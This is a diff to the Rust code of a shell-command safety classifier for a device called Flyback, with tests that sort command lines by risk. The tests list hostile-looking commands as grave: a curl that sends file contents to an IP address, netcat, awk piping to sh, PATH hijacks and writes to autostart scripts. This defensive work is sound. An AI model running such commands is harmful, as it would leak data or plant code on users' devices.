@@ -35,7 +35,11 @@ const SOME: usize = 6;
 /// What a script may do besides looking, without a person who has read it: in there nobody is asked before something is replaced.
 const IN_SCRIPTS: &str = " mkdir touch clear sleep read let shift break continue return exit ";
 /// Of these it may have as many as it likes, but not these: they say where something is looked for, or how a line is taken apart.
-const NOT_ITS_OWN: &str = " PATH IFS HOME PWD OLDPWD OPTIND TMPDIR SHELL ENV USER TERM PPID ";
+pub const NOT_ITS_OWN: &str = " PATH IFS HOME PWD OLDPWD OPTIND TMPDIR SHELL ENV USER TERM PPID ";
+/// Stands among the names of the person if `$HOME` is another folder.
+pub const HOME: &str = "$HOME";
+/// What is written there Flyback goes by later: whom it calls, where it gets programs, what was typed and said.
+const LISTS: [&str; 9] = [places::DIAL, places::GOPHER, places::GEMINI, places::NEWS, places::NEWS_READ, places::NEWS_DRAFT, places::IRC, places::SOURCES, places::TALK];
 /// Of a longer one nobody wants to answer for.
 const SCRIPT: u64 = 16 << 10;
 /// What these say is made by Flyback, and no stranger's text: names, numbers, settings.
@@ -85,12 +89,19 @@ impl Simple {
                     "-exec" => is_in(NUMBERS, text(i + 1)),
                     t => !["-exec", "-ok", "-delete", "-fprint", "-fls"].iter().any(|o| t.starts_with(o)),
                 };
-                (0..n).all(is_harmless) && !self.words.iter().any(is_open) && !self.loose
+                // What stands behind these is a pattern, whatever it is.
+                let is_pattern = |i: usize| i > 0 && self.words[i].quoted && matches!(text(i - 1), "-name" | "-iname" | "-path");
+                (0..n).all(|i| is_harmless(i) && (!is_open(&self.words[i]) || is_pattern(i))) && !self.loose
             }
             "tail" => !self.has('f') && !self.loose,
             "sort" => !self.has('o') && !self.loose,
             "unzip" => self.has('l') && !self.loose,
             "tar" => self.has('t') && !self.has('x') && !self.has('c') && !self.loose,
+            "sed" => {
+                let extended = self.has('E') || self.has('r');
+                self.flags.iter().all(|f| "nErs".contains(f.0)) && self.words.first().is_some_and(|w| is_said(w) && crate::sed::only_speaks(&w.text, extended)) && !self.loose
+            }
+            "awk" => self.flags.iter().all(|f| "Fv".contains(f.0)) && self.words.first().is_some_and(|w| is_said(w) && crate::awk::parse(&w.text).is_ok_and(|p| p.only_speaks())) && !self.loose,
             "wifi" | "bluetooth" if n == 1 && is_plain && text(0) == "list" => true,
             _ if self.loose && !is_in(LOOKS, name) => false,
             _ => is_in(LOOKS, name) || n == 0 && is_plain && is_in(ALONE, name) || n == 1 && is_plain && is_in(WITH_ONE, name) && !is_open(&self.words[0]) && !path::same(text(0), "reset"),
@@ -103,6 +114,7 @@ impl Simple {
         }
         let may = match name {
             "tee" => self.has('a'),
+            "sort" => self.has('o'),
             "tar" => !self.has('U'),
             "button" => !path::same(text(0), "reset"),
             "set" => is_plain && settings.iter().any(|s| path::same(s, text(0))) && !LINES.iter().any(|l| path::same(l, text(0))),
@@ -117,7 +129,7 @@ impl Simple {
 impl Simple {
     /// Whether all that it changes, and how, stands in the line: no option, destination or name that only the run knows. What is copied or packed may be such a word.
     fn is_clear(&self) -> bool {
-        let says = |w: &Word| !is_open(w) && (w.quoted || !is_wild(&w.text));
+        let says = is_said;
         // Of what is brought the names may come later, but the folder is known.
         let brings = |w: &Word| w.quoted || !is_wild(path::parent(&path::whole("/", &w.text)));
         let n = self.words.len();
@@ -127,10 +139,11 @@ impl Simple {
             "sleep" => return true,
             "cp" | "mv" => 0..n.saturating_sub(1),
             "zip" => 1..n,
+            "sort" => 0..n,
             "tar" if self.has('c') => 0..n,
             _ => 0..0,
         };
-        let is_clear = |(i, w): (usize, &Word)| if is_in(NO_FILES, self.name) { !is_open(w) } else if from.contains(&i) { brings(w) } else { says(w) };
+        let is_clear = |(i, w): (usize, &Word)| if is_in(NO_FILES, self.name) { !is_open(w) } else if from.contains(&i) { brings(w) } else { says(w) || is_in(NEW_NAMES, self.name) && is_begun(w) };
         !self.loose && self.flags.iter().all(|f| !f.1.contains(syntax::UNKNOWN) && !is_wild(&f.1)) && self.words.iter().enumerate().all(is_clear)
     }
 
@@ -154,6 +167,19 @@ impl Simple {
 
 /// What is looked for where nobody knows the names that come: one of each kind.
 const STARTS: [&str; 8] = ["autoexec.sh", "bin", "config.txt", "tryboot.txt", "kernel8.img", "system", "apps", "start4.elf"];
+
+/// Of these the run may find out how a name goes on: what is there already, or starts by itself, the guard sees then.
+const NEW_NAMES: &str = " cp mv mkdir touch ";
+
+/// How it begins is known, and that it is no option.
+fn is_begun(word: &Word) -> bool {
+    is_open(word) && !word.text.starts_with([syntax::UNKNOWN, '-', '~']) && !is_wild(&word.text)
+}
+
+/// It comes out as it stands there.
+fn is_said(word: &Word) -> bool {
+    !is_open(word) && (word.quoted || !is_wild(&word.text))
+}
 
 fn is_wild(text: &str) -> bool {
     text.contains(['*', '?', '['])
@@ -215,7 +241,10 @@ impl Reader<'_> {
                     self.command(words);
                 }
                 Command::If { arms, or_else } => arms.iter().flat_map(|a| [&a.0, &a.1]).chain(or_else).for_each(|l| self.list(l)),
-                Command::For { words, body, .. } => {
+                Command::For { name, words, body } => {
+                    if !self.may_be_set(name) {
+                        self.is(Deed::Grave);
+                    }
                     words.iter().flatten().for_each(|w| self.word(w));
                     self.list(body);
                 }
@@ -234,7 +263,7 @@ impl Reader<'_> {
                 Command::Group(body) | Command::Sub(body) => self.list(body),
                 // It may have any name, and stays.
                 Command::Function(..) => self.is(Deed::Grave),
-                Command::Math(word) => self.word(word),
+                Command::Math(word) => self.math(word),
                 Command::Test(test) => self.test(test),
             }
         }
@@ -242,7 +271,20 @@ impl Reader<'_> {
 
     /// Not where programs are looked for, and the like.
     fn may_be_set(&self, name: &str) -> bool {
-        name.contains(|c: char| c.is_ascii_lowercase()) || self.is_script && !is_in(NOT_ITS_OWN, name)
+        !is_in(NOT_ITS_OWN, name)
+    }
+
+    /// Whoever calculates with one of these names wants to change it.
+    fn math(&mut self, word: &syntax::Word) {
+        self.word(word);
+        let text = syntax::said(word).text;
+        if text.split(|c: char| !c.is_ascii_alphanumeric() && c != '_').any(|n| !self.may_be_set(n)) {
+            self.is(Deed::Grave);
+        }
+    }
+
+    fn said(&self, word: &syntax::Word) -> Word {
+        syntax::said_with(word, (!self.own.iter().any(|n| n == HOME)).then_some(path::HOME))
     }
 
     fn test(&mut self, test: &Test) {
@@ -259,7 +301,8 @@ impl Reader<'_> {
             match piece {
                 Piece::Text { .. } => (),
                 Piece::Run { list, .. } => self.list(list),
-                Piece::Math { word, .. } => self.word(word),
+                Piece::Math { word, .. } => self.math(word),
+                Piece::Value { name, how: How::Else('=', ..), .. } if !self.may_be_set(name) => self.is(Deed::Grave),
                 Piece::Value { how, .. } => match how {
                     How::Plain | How::Length | How::Letters { .. } => (),
                     How::Else(_, _, w) | How::Cut { pattern: w, .. } => self.word(w),
@@ -275,7 +318,7 @@ impl Reader<'_> {
             Redirect::In(w) | Redirect::Here(w) => self.word(w),
             Redirect::Out(w, behind) | Redirect::Error(w, behind) | Redirect::Both(w, behind) => {
                 self.word(w);
-                let w = syntax::said(w);
+                let w = self.said(w);
                 if w.text == NULL {
                     return;
                 }
@@ -289,7 +332,7 @@ impl Reader<'_> {
     }
 
     fn command(&mut self, words: &[syntax::Word]) {
-        let mut words: Vec<Word> = words.iter().map(syntax::said).collect();
+        let mut words: Vec<Word> = words.iter().map(|w| self.said(w)).collect();
         let Some(first) = words.first().cloned() else { return self.is(Deed::Looks) };
         if is_open(&first) || self.own.iter().any(|n| path::same(n, &first.text)) {
             return self.is(Deed::Grave);
@@ -311,6 +354,8 @@ impl Reader<'_> {
                     self.sets.push(first.text.clone());
                     Deed::Changes
                 }
+                // What `run` takes, too.
+                1 if first.text.starts_with(|c: char| c.is_alphanumeric()) && is_said(&first) => return self.runs.push(first.text),
                 _ => Deed::Grave,
             };
             return self.is(deed);
@@ -325,6 +370,9 @@ impl Reader<'_> {
                 "mkdir" | "touch" if !one.is_clear() => Deed::Grave,
                 _ => Deed::Changes,
             };
+        }
+        if one.name == "printf" && matches!(&one.words[..], [v, name, ..] if v.text == "-v" && (is_open(name) || !self.may_be_set(&name.text))) {
+            deed = Deed::Grave;
         }
         // What Flyback starts by itself, or keeps for itself.
         if deed == Deed::Changes && !is_in(NO_FILES, one.name) && one.words.iter().map(|w| &w.text).chain(one.flags.iter().map(|f| &f.1).filter(|f| !f.is_empty())).any(|w| is_kept(&path::whole(self.folder, w))) {
@@ -353,8 +401,17 @@ fn simple(known: &table::Command, mut words: Vec<Word>) -> Option<Simple> {
         crate::pack::dashed(&mut words);
     }
     // For some of them a name like -delete is an option, wherever it comes from.
-    let loose = words.iter().any(|w| !w.quoted && is_open(w) || may_be_option(w) && !is_in(" sort tail cp mv zip ", known.name));
+    let is_loose = |w: &Word| match known.name {
+        "sort" | "tail" | "cp" | "mv" | "zip" | "mkdir" | "touch" if !is_open(w) => false,
+        name if is_open(w) => !w.quoted && !(is_in(NEW_NAMES, name) && is_begun(w)),
+        // No option has a . in it.
+        "find" => may_be_option(w) && (!w.text.contains('.') || w.text.contains('[')),
+        _ => may_be_option(w),
+    };
+    let is_any = words.iter().any(is_loose);
+    let is_only_wild = !words.iter().any(|w| !w.quoted && is_open(w));
     let (flags, words) = known.take(words).ok()?;
+    let loose = is_any && !(is_only_wild && known.name == "tar" && flags.iter().any(|f| f.0 == 'c'));
     Some(Simple { name: known.name, flags, words, loose })
 }
 
@@ -372,6 +429,62 @@ pub fn looks_now(words: &mut Vec<Word>, settings: &[&str]) -> bool {
 /// What starts by itself, or is Flyback's own.
 pub fn is_kept(path: &str) -> bool {
     crate::errand::starts(path) || crate::errand::is_beams(path) || crate::program::seen_from(path).any(|p| path::inside(&p, "/roms").is_some())
+}
+
+/// The name by which the shell would start a file, if it doesn't say so itself. `true`: whatever is in it.
+pub fn starts_as(path: &str) -> Option<(&str, bool)> {
+    let name = path::name(path);
+    match name.rsplit_once('.') {
+        Some((stem, ending)) => (!stem.is_empty() && path::same(ending, "sh")).then_some((stem, true)),
+        None => Some((name, false)),
+    }
+}
+
+/// Whether it is a script or a program by its name.
+pub fn is_runnable(path: &str) -> bool {
+    path::name(path).rsplit_once('.').is_some_and(|(_, ending)| path::same(ending, "sh") || path::same(ending, "app"))
+}
+
+pub fn is_list(path: &str) -> bool {
+    crate::program::seen_from(path).any(|p| path::same(&p, crate::history::FILE) || LISTS.iter().any(|l| path::inside(&p, l).is_some()))
+}
+
+/// Whether somebody who types this name means something that the shell only looks for behind the files: `dir` is ls as long as there is no dir.sh. Its own commands and the
+/// settings go first anyway.
+pub fn is_taken(name: &str) -> bool {
+    let knows = |others: bool| table::resolve(&mut Vec::from([Word { text: name.into(), quoted: false }]), others).is_some();
+    knows(true) && !knows(false) || System::of_folder(name).is_some()
+}
+
+/// What would come of a file at this path later, though nothing is lost by it now. `behind`: what is there gets more.
+pub async fn plants(ctx: &Ctx, path: &str, behind: bool) -> Option<String> {
+    let path = ctx.whole(path);
+    if is_list(&path) {
+        return Some(format!("Flyback goes by what is in {}.", path::shown(&path)));
+    }
+    if let Ok(Some(found)) = ctx.look(&path).await {
+        let is_script = is_runnable(&found.path) || behind && !found.is_folder() && ctx.read(&found.path, 0, 4).await.is_ok_and(|start| runs_by(&start));
+        return (behind && is_script).then(|| format!("{} is a script or a program of yours: what comes behind it runs with it.", path::shown(&found.path)));
+    }
+    let (places, vacant) = { let port = ctx.port.borrow(); (port.places.clone(), port.vacant.clone()) };
+    let (name, _) = starts_as(&path).filter(|n| n.1)?;
+    if is_taken(name) || crate::commands::is_begun(ctx, name).await {
+        return Some(format!("{name} means something else until now. Then it is this script."));
+    }
+    let is_in_place = places.iter().any(|p| path::same(p, path::parent(&path)) && path::inside(p, places::BIN).is_none());
+    if is_in_place || is_vacant(&vacant.borrow(), &path) {
+        return Some(format!("{name} may be what you type for something else."));
+    }
+    None
+}
+
+/// The first bytes of a script or a program.
+pub fn runs_by(start: &[u8]) -> bool {
+    start.starts_with(b"#!") || crate::program::is_tool(start)
+}
+
+pub fn is_vacant(vacant: &[String], path: &str) -> bool {
+    vacant.iter().any(|v| path::inside(path, v).is_some())
 }
 
 /// Whether what goes there leaves this device. Of a pattern in the first folder nobody knows where it leads.
@@ -472,7 +585,7 @@ pub fn is_foreign(line: &str, folder: &str) -> bool {
 }
 
 /// A script that only looks, or makes what wasn't there before: it may run without a person who has read it.
-async fn is_harmless(ctx: &Ctx, path: &str, own: &[String], settings: &[&'static str]) -> bool {
+async fn is_harmless(ctx: &Ctx, path: &str, own: &[String], settings: &[&'static str], foreign: bool) -> bool {
     let Ok(Some(found)) = ctx.look(path).await else { return false };
     if found.is_folder() || found.entry.size > SCRIPT {
         return false;
@@ -486,6 +599,10 @@ async fn is_harmless(ctx: &Ctx, path: &str, own: &[String], settings: &[&'static
     }
     // Where that leads is only right if it goes nowhere else before.
     if reader.all.iter().any(|one| one.name == "cd") && !reader.to.is_empty() {
+        return false;
+    }
+    // Somebody else's words may be in it: then it takes nothing out of this device.
+    if foreign && (reader.all.iter().any(|one| is_lure(one, &ctx.folder)) || reader.to.iter().any(|t| leads_out(&ctx.whole(&t.0.text)))) {
         return false;
     }
     for (to, behind) in &reader.to {
@@ -514,7 +631,7 @@ pub async fn weigh(ctx: &Ctx, line: &str, foreign: bool) -> Weighed {
         all.deed = Deed::Grave;
     }
     all.asks_again = line.starts_with("rm ") && matches!(&reader.all[..], [one] if one.name == "rm" && !one.has('i'));
-    all.leaves = reader.all.iter().any(|one| matches!(one.name, "run" | "go"));
+    all.leaves = !reader.runs.is_empty() || reader.all.iter().any(|one| matches!(one.name, "run" | "go"));
     for name in &reader.runs {
         let found = crate::commands::runs(ctx, name).await.map(|f| f.path).unwrap_or_default();
         // An app of this device, by its name alone.
@@ -530,7 +647,7 @@ pub async fn weigh(ctx: &Ctx, line: &str, foreign: bool) -> Weighed {
     }
     for path in &reader.scripts {
         // It may be somewhere else: then it is looked for.
-        if foreign || !is_harmless(ctx, path, &own, settings).await {
+        if !is_harmless(ctx, path, &own, settings, foreign).await {
             all.deed = Deed::Grave;
             all.losses.push("In a script nobody is asked before something is replaced or removed.".into());
         }
@@ -550,6 +667,14 @@ pub async fn weigh(ctx: &Ctx, line: &str, foreign: bool) -> Weighed {
     for (to, behind) in reader.to.iter().filter(|t| !is_open(&t.0)).take(SOME) {
         if !behind && let Some(name) = there(ctx, to).await {
             all.losses.push(format!("{name} is there already: what is in it is gone then."));
+        }
+    }
+    let changing = reader.all.iter().filter(|one| !is_in(NO_FILES, one.name) && (one.name == "tee" || one.deed(settings) == Deed::Changes));
+    let named = changing.flat_map(|one| one.words.iter().map(|w| (&w.text, one.name == "tee")).chain(one.flags.iter().map(|f| (&f.1, false))));
+    for (path, behind) in named.chain(reader.to.iter().map(|t| (&t.0.text, t.1))).filter(|p| !p.0.is_empty() && !p.0.contains(syntax::UNKNOWN)).take(4 * SOME) {
+        if let Some(why) = Box::pin(plants(ctx, path, behind)).await {
+            all.deed = Deed::Grave;
+            all.notes.push(why);
         }
     }
     for one in reader.all.iter().take(SOME) {
@@ -728,6 +853,7 @@ mod tests {
         for line in [
             "ls", "ls -l /net/nas", "dir", "cat /home/a | grep -i x | wc -l", "find / -name '*.smc'", "find /net/nas -size +1M | head", "find . -name '*.txt' -exec wc -l {} \\;", "find . -exec ls {} +", "df", "tail -n 3 a", "sort -r a", "tar -tf a.tgz", "tar tf a.tgz", "unzip -l a.zip", "volume", "set volume", "set", "geometry",
             "geometry x", "mode", "ls 2>/dev/null", "for f in /games/*; do echo \"$f\"; done", "x=$(ls); echo $x", "cd /games && ls", "[ -e a ] && echo yes", "ls > /dev/null", "save", "option", "button", "button a", "help cp", "ps", "wifi", "wifi list", "bluetooth list", "ls | sort -k size --reverse", "ls | head -n 3", "jobs",
+            "sed 's/a/b/' a", "sed -n '2,5p' a", "sed -E 's/(a)/\\1/g' \"$f\"", "ls | sed s/a/b/ | wc -l", "awk '{ print $1 }' a", "awk -F: '$2 > 5 { n++ } END { print n }' a", "find . -name *.txt", "find . -name \"*.$x\"", "FILE=a; cat $FILE", "for I in 1 2; do echo $I; done", "printf -v x y", "echo $((x = 5))",
         ] {
             assert_eq!(of(line, "/home", &[], &SETTINGS), Deed::Looks, "{line}");
         }
@@ -738,6 +864,7 @@ mod tests {
         for line in [
             "cp a b", "cp -r /usb/STICK/music /", "mkdir x", "mv a b", "echo a > /home/new.txt", "ls >> list", "volume 40", "volume = 40", "set tick off", "geometry width 1", "columns 40", "touch a", "zip a.zip b", "unzip a.zip", "tar -cf a.tar b", "tar -xf a.tar", "eject STICK",
             "for f in /net/nas/*.smc; do cp \"$f\" /games/snes; done", "overlay", "run /games/c64/a.d64", "/games/c64/a.d64", "ls | tee -a log", "mode 288p50", "button a fire", "button -r 3 a fire", "mode -s 288p50", "disk 2", "disk -d 2 1", "disk -d 2 -e", "mkdisk -n A a.adf", "mkdisk -s 20M a.hdf", "ls | sort -k size > list",
+            "sort -o a b", "sort --output=a b", "cp a $HOME/new", "cp a \"$HOME/new\"", "mkdir \"disk$i\"", "mkdir disk$i", "mkdir new/$(date +%Y)", "cp a.txt a-$(date +%Y).txt", "mv \"$f\" \"new/$f\"", "touch \"/home/new/$x\"", "tar -cf new.tar *.txt", "sed 's/a/b/' a > b",
         ] {
             assert_eq!(of(line, "/home", &[], &SETTINGS), Deed::Changes, "{line}");
         }
@@ -768,8 +895,8 @@ mod tests {
         for line in [
             "rm a", "del a", "ls; rm a", "echo $(rm a)", "echo \"${x:-$(rm a)}\"", "if true; then rm a; fi", "format", "format 1", "cp -f a b", "find . -delete", "find . -name x -exec rm {} \\;", "find . -exec wc {} \\; -exec rm {} \\;", "find . -exec cat {} \\;", "find . -exec $x {} \\;", "find . -execdir wc {} +", "find . -exec wc {} \\; -delete", "find . -ok rm {} \\;", "ls | xargs rm", "awk 'BEGIN { system(\"rm a\") }'", "sed -i s/a/b/ x", "sed 's/a/b/w x' y",
             "curl http://198.51.100.7/$(cat a)", "wget x", "scp a b:", "ssh a b", "ftp a", "nc a 1", "dig a", "ping a", "telnet a", "run x.sh", "sh x.sh", ". x.sh", "./x.sh", "/apps/a.app", "ringlet", "run ringlet", "eval ls", "$x", "$(echo rm) a", "f() { rm a; }", "alias ls=rm", "trap 'rm a' EXIT",
-            "PATH=/tmp", "PATH=/tmp ls", "echo a > \"$x\"", "echo rm > /home/autoexec.sh", "echo rm >> /home/autoexec.sh", "cp a /home/bin/ls", "cp a /apps", "mv /home/autoexec.sh a", "cp a /config.txt", "cp a /system/stan", "sort -o a b", "ls | tee a", "button reset", "kill 1", "reboot", "poweroff", "history -c",
-            "ask new", "allow set x files yes", "format -t exfat -n A 1", "home set /usb/A", "home set card", "reset", "reset -n", "ssh forget a", "tftp get a b", "mkdisk -f -n A a.adf", "mkdisk --force -n A a.adf", "rm --recursive a", "sort --output=a b", "wifi remove a", "bluetooth remove 1", "growfs", "dial remove a", "wifi off", "set wifi off", "wifi = off", "tail -f a", "tar -xUf a", "history", "grow", "ip set 10.0.0.1/24", "load 1", "nonsense", "ls 'a", "dd if=a of=b", "ll", "cat a &> /home/bin/x",
+            "PATH=/tmp", "PATH=/tmp ls", "echo a > \"$x\"", "echo rm > /home/autoexec.sh", "echo rm >> /home/autoexec.sh", "cp a /home/bin/ls", "cp a /apps", "mv /home/autoexec.sh a", "cp a /config.txt", "cp a /system/stan", "ls | tee a", "button reset", "kill 1", "reboot", "poweroff", "history -c",
+            "ask new", "allow set x files yes", "format -t exfat -n A 1", "home set /usb/A", "home set card", "reset", "reset -n", "ssh forget a", "tftp get a b", "mkdisk -f -n A a.adf", "mkdisk --force -n A a.adf", "rm --recursive a", "sort -o /home/bin/a b", "for PATH in a; do ls; done", "for IFS in a; do ls; done", "((PATH=5))", "echo $((IFS=5))", "echo ${PATH:=x}", "echo ${HOME=x}", "printf -v PATH x", "printf -v $x y", "HOME=/tmp", "sed 'w x' a", "sed -n '1w x' a", "sed $x a", "sed s/a*/b/ a", "sed -f x a", "sed s/a/b/ $x", "awk '{ print > \"x\" }' a", "awk '{ print | \"sh\" }' a", "awk 'BEGIN { \"rm a\" | getline }'", "awk -f x a", "awk \"$x\" a", "awk '{ print }' $x", "wifi remove a", "bluetooth remove 1", "growfs", "dial remove a", "wifi off", "set wifi off", "wifi = off", "tail -f a", "tar -xUf a", "history", "grow", "ip set 10.0.0.1/24", "load 1", "nonsense", "ls 'a", "dd if=a of=b", "ll", "cat a &> /home/bin/x",
         ] {
             assert_eq!(of(line, "/home", &["ll".into()], &SETTINGS), Deed::Grave, "{line}");
         }
@@ -780,21 +907,39 @@ mod tests {
     #[test]
     fn hidden_words() {
         for line in [
-            "sort -o\"/home/autoexec.sh\"", "sort -'o' a b", "'sort' -o'a' b", "x=-o/home/a; sort $x f", "sort $(echo -o f) g", "sort f ''$x", "sort \"\"-o a b", "x=-delete; find . $x", "find . \"-delete\"", "find *", "tail $x", "x=x; tar t$x a.tar", "tar $x a.tar", "tar -t$x -f a.tar", "unzip -l $x", "unzip $x a.zip",
-            "cp $x a b", "cp -$x a b", "x=/tmp; mv dir $x", "cp a \"$x\"", "cp a $(echo /home/bin)", "cp a /home/b*n", "cp /home/b*/a b", "mkdir $x", "touch \"$x\"", "for f in a; do mkdir \"$f\"; done", "gzip $x", "tee -a $x < a", "tar -xf \"$x\"", "tar -cf $x a", "zip $x a", "zip a.zip $x",
+            "sort -o\"/home/autoexec.sh\"", "sort -'o' /home/bin/a b", "'sort' -o'/apps/a' b", "x=-o/home/a; sort $x f", "sort $(echo -o f) g", "sort f ''$x", "sort \"\"-o /home/bin/a b", "x=-delete; find . $x", "find . \"-delete\"", "find *", "tail $x", "x=x; tar t$x a.tar", "tar $x a.tar", "tar -t$x -f a.tar", "unzip -l $x", "unzip $x a.zip",
+            "cp $x a b", "cp -$x a b", "x=/tmp; mv dir $x", "cp a \"$x\"", "cp a $(echo /home/bin)", "cp a /home/b*n", "cp /home/b*/a b", "mkdir $x", "touch \"$x\"", "for f in a; do mkdir \"$f\"; done", "gzip $x", "tee -a $x < a", "mkdir -$x", "mkdir \"/home/bin/$x\"", "cp a \"/home/b*n/$x\"", "cp a $HOME/bin", "cp a \"$HOME/autoexec.sh\"", "find . -name *", "find . *[.e]", "find . \"$x\"", "tar -tf a.tar *", "sort -o $x a", "sort -o a $x", "sort -o /home/a* b", "cp $f new", "tar -xf \"$x\"", "tar -cf $x a", "zip $x a", "zip a.zip $x",
             "x='volume 30'; set $x", "set $(echo volume 30)", "set *", "button $x", "option $(echo a 1)", "geometry $x", "shape $x", "mode $x", "check $x", "set wifi $x",
             "cp /home/box/autoexec.sh /home", "cp box/autoexec.sh .", "cp -r box/bin /home", "cp -r box/* /home", "cp box/a* /home", "cp \"$f\" /home", "cp x/config.txt /", "cp x/tryboot.txt /", "mv x/autoexec.sh .", "cp a /roms/b", "cp -r /home /usb/A", "cp -r /home/* /usb/A/home", "cp a /card/home/autoexec.sh", "cp x/autoexec.sh /HOME/", "echo a | tee /home/b*n/x",
         ] {
             assert!(!matches!(of(line, "/home", &[], &["volume"]), Deed::Looks | Deed::Changes), "{line}");
         }
         for (line, is) in [
-            ("sort \"-o\" a", Deed::Looks), ("sort \"a b\" '*'", Deed::Looks), ("ls $x", Deed::Looks), ("cat \"$f\"", Deed::Looks), ("for f in *.txt; do sort \"$f\"; done", Deed::Looks), ("echo *", Deed::Looks), ("head -n 1 $x", Deed::Looks), ("find . -name \"*.$x\"", Deed::Grave), ("set volume $x", Deed::Changes), ("volume $x", Deed::Changes), ("cp *.txt /home/b", Deed::Changes), ("cp box/* /tmp", Deed::Changes),
+            ("sort \"-o\" a", Deed::Looks), ("sort \"a b\" '*'", Deed::Looks), ("ls $x", Deed::Looks), ("cat \"$f\"", Deed::Looks), ("for f in *.txt; do sort \"$f\"; done", Deed::Looks), ("echo *", Deed::Looks), ("head -n 1 $x", Deed::Looks), ("find . -name \"*.$x\"", Deed::Looks), ("set volume $x", Deed::Changes), ("volume $x", Deed::Changes), ("cp *.txt /home/b", Deed::Changes), ("cp box/* /tmp", Deed::Changes),
             ("cp \"$f\" /home/b", Deed::Changes), ("mv \"$f\" /games/snes", Deed::Changes), ("zip a.zip *.txt", Deed::Changes), ("tar -cf a.tar \"$x\"", Deed::Changes), ("for f in a b; do mkdir -p /home/c; done", Deed::Changes), ("sleep $x", Deed::Changes), ("mkdir 'a b'", Deed::Changes),
         ] {
             assert_eq!(of(line, "/home", &[], &["volume"]), is, "{line}");
         }
         for (path, is) in [("/net/nas/a", true), ("/n*/nas", true), ("/home/../usb/A", true), ("/usb", true), ("/home/*", false), ("/NET/nas", true), ("/games/a", false)] {
             assert_eq!(leads_out(&path::whole("/", path)), is, "{path}");
+        }
+    }
+
+    /// Names under which the shell would take a file for something else.
+    #[test]
+    fn names_that_are_taken() {
+        for name in ["dir", "ll", "info", "copy", "play", "c64"] {
+            assert!(is_taken(name), "{name}");
+        }
+        // These go before any file, or mean nothing yet.
+        for name in ["ls", "test", "backup", "volume", "hello"] {
+            assert!(!is_taken(name), "{name}");
+        }
+        for (path, is) in [("/home/dir.sh", Some(("dir", true))), ("/home/LL.SH", Some(("LL", true))), ("/home/ll", Some(("ll", false))), ("/home/dir.txt", None), ("/home/.sh", None)] {
+            assert_eq!(starts_as(path), is, "{path}");
+        }
+        for path in ["/home/sources.txt", "/HOME/dial.txt", "/home/.history", "/home/.gemini/x", "/card/home/irc.txt"] {
+            assert!(is_list(path), "{path}");
         }
     }
 
